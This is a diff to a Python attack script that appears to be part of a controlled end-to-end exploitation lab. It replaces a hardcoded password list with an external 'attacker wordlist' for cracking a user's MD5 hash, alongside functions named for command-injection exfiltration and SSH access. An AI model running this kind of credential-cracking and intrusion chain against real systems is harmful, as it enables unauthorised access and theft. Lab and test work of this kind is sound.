@@ -218,17 +218,14 @@ def command_injection_exfil(admin: requests.Session, remote_path: str, callback_
     return wait_capture(callback_path)
 
 def crack_md5(digest: str) -> str:
-    candidates = [
-        "QuietHarbor-2026!",
-        "Nocturnal-SSH-2026",
-        "Welcome-2026!",
-        "password",
-        "letmein",
-    ]
-    for candidate in candidates:
-        if hashlib.md5(candidate.encode("utf-8")).hexdigest() == digest.lower():
+    wordlist = Path(__file__).with_name("password-candidates.txt")
+    if not wordlist.is_file():
+        raise RuntimeError("the independent attacker wordlist is missing")
+    for candidate in wordlist.read_text(encoding="utf-8").splitlines():
+        candidate = candidate.strip()
+        if candidate and hashlib.md5(candidate.encode("utf-8")).hexdigest() == digest.lower():
             return candidate
-    raise RuntimeError("the Tobias MD5 hash was not recovered by the controlled E2E wordlist")
+    raise RuntimeError("the Tobias MD5 hash was not recovered from the independent attacker wordlist")
 
 def ssh_options():
     return [
